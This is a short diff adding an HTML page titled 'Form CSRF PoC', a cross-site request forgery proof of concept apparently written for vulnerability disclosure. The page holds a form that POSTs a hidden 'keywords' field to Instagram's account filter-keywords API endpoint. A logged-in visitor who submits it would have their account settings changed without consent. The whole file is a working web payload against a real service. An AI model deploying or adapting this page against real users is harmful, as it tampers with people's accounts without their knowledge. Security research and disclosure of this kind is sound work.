@@ -1,0 +1,10 @@
+<!DOCTYPE html>
+<html lang="en">
+	<body>
+		<h1>Form CSRF PoC</h1>
+		<form method="POST" action="https://i.instagram.com/api/v1/accounts/set_post_filter_keywords/">
+			<input type="hidden" name="keywords" value="Hello">
+			<input type="submit" value="Submit Request">
+		</form>
+	</body>
+</html>
